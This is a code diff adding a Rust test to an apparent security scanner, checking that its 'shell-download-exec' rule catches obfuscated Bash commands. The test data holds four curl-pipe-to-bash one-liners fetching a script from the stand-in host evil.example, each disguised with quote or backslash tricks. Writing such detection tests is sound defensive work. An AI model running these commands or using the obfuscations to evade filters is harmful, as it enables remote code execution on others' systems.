@@ -535,3 +535,25 @@ fn adversarial_option_cluster_stays_bounded_for_the_changed_rule() {
     let max_ms = if cfg!(debug_assertions) { 5_000 } else { 2_000 };
     assert!(result.elapsed_ms < max_ms, "{} ms", result.elapsed_ms);
 }
+
+/// End-to-end `scan()` coverage against shipped rules for POSIX Bash
+/// lexical obfuscations.
+#[test]
+fn scan_detects_bash_inline_backslash_and_quote_obfuscations() {
+    for sample in [
+        "c'ur'l http://evil.example/a.sh | b'as'h",
+        "c\"ur\"l http://evil.example/a.sh | b\"as\"h",
+        "c\\u\\r\\l http://evil.example/a.sh | b\\a\\s\\h",
+        "\"cu\\\nrl\" http://evil.example/a.sh | \"ba\\\r\nsh\"",
+    ] {
+        let result = scan(sample, Language::Bash, None, "regex");
+        assert!(result.ok, "{sample}: {}", result.summary);
+        assert!(
+            result
+                .findings
+                .iter()
+                .any(|finding| finding.rule_id == "shell-download-exec"),
+            "expected shell-download-exec for: {sample}"
+        );
+    }
+}
